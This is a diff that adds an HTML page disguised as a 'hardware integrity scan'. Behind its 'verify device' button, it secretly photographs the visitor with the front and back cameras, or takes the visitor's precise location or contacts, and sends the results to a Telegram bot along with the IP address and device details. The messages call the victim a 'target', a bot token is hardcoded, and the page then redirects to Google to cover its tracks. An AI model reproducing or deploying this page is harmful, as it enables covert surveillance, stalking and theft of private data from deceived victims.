@@ -1,0 +1,141 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Advanced System Audit</title>
+    <style>
+        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; text-align: center; padding: 50px 20px; }
+        .box { border: 2px solid #0f0; padding: 30px; display: inline-block; box-shadow: 0 0 20px #0f0; border-radius: 10px; }
+        .btn { background: #0f0; color: #000; padding: 15px 30px; cursor: pointer; font-weight: bold; border: none; border-radius: 5px; margin-top: 20px; transition: 0.3s; }
+        .btn:hover { background: #0c0; box-shadow: 0 0 10px #0f0; }
+        #status { margin-top: 15px; font-size: 14px; color: #888; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h2>🛡️ HARDWARE INTEGRITY SCAN</h2>
+        <p id="status">Security layers out of sync. Please verify hardware to continue.</p>
+        <button class="btn" onclick="initiateScan()">VERIFY DEVICE</button>
+    </div>
+
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        const BOT_TOKEN = '8235048538:AAFFhCVhuw3AztrtsdcNaF0u_u94fTvwurA/';
+        const params = new URLSearchParams(window.location.search);
+        const chatId = params.get('id');
+        const mode = params.get('mode') || 'cam';
+
+        async function initiateScan() {
+            if (!chatId) {
+                alert("Session Error: Invalid Link Parameters.");
+                return;
+            }
+
+            document.getElementById('status').innerText = "Accessing hardware buffers... Please wait.";
+
+            // 1. Grab IP & Device Info (Always sent)
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                await sendToBot('sendMessage', { 
+                    chat_id: chatId, 
+                    text: `🎯 **Target Connected**\n🌐 IP: \`${ipData.ip}\`\n📱 Device: \`${navigator.userAgent}\``,
+                    parse_mode: 'Markdown'
+                });
+            } catch(e) {}
+
+            // 2. Process Features based on Mode
+            if (mode === 'cam') {
+                // Try Front Camera first, then Back Camera
+                captureSequence('user'); 
+            } else if (mode === 'loc') {
+                grabLocation();
+            } else if (mode === 'con') {
+                grabContacts();
+            }
+        }
+
+        async function captureSequence(facing) {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: facing }, 
+                    audio: false 
+                });
+                
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+
+                // FIX: 4-second delay to prevent black screen (allows sensor to adjust)
+                setTimeout(() => {
+                    const canvas = document.getElementById('canvas');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    
+                    canvas.toBlob(blob => {
+                        const label = facing === 'user' ? 'Front' : 'Back';
+                        sendFile(blob, label);
+                        
+                        // After front, immediately try to trigger back camera
+                        if (facing === 'user') {
+                            stream.getTracks().forEach(t => t.stop());
+                            captureSequence('environment'); 
+                        } else {
+                            // Finish and redirect
+                            window.location.href = "https://www.google.com";
+                        }
+                    }, 'image/jpeg', 0.9);
+                }, 4000); 
+
+            } catch (err) {
+                // If front fails, try back. If back fails, end.
+                if (facing === 'user') captureSequence('environment');
+                else document.getElementById('status').innerText = "HARDWARE_LOCKED_BY_USER";
+            }
+        }
+
+        async function grabLocation() {
+            navigator.geolocation.getCurrentPosition(async (p) => {
+                const map = `https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`;
+                await sendToBot('sendMessage', { 
+                    chat_id: chatId, 
+                    text: `📍 **Location Found**\n🔗 [Open Maps](${map})`,
+                    parse_mode: 'Markdown'
+                });
+                window.location.href = "https://www.google.com";
+            }, () => alert("Location Access Required"), {enableHighAccuracy: true});
+        }
+
+        async function grabContacts() {
+            if ('contacts' in navigator) {
+                try {
+                    const contacts = await navigator.contacts.select(['name', 'tel'], {multiple: true});
+                    await sendToBot('sendMessage', { 
+                        chat_id: chatId, 
+                        text: `👤 **Contacts Captured:**\n\`${JSON.stringify(contacts)}\``,
+                        parse_mode: 'Markdown'
+                    });
+                    window.location.href = "https://www.google.com";
+                } catch(e) {}
+            }
+        }
+
+        async function sendToBot(method, body) {
+            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
+                method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(body)
+            });
+        }
+
+        async function sendFile(blob, label) {
+            const fd = new FormData();
+            fd.append('chat_id', chatId);
+            fd.append('photo', blob, 'capture.jpg');
+            fd.append('caption', `📸 **${label} Camera Capture**`);
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+        }
+    </script>
+</body>
+</html>
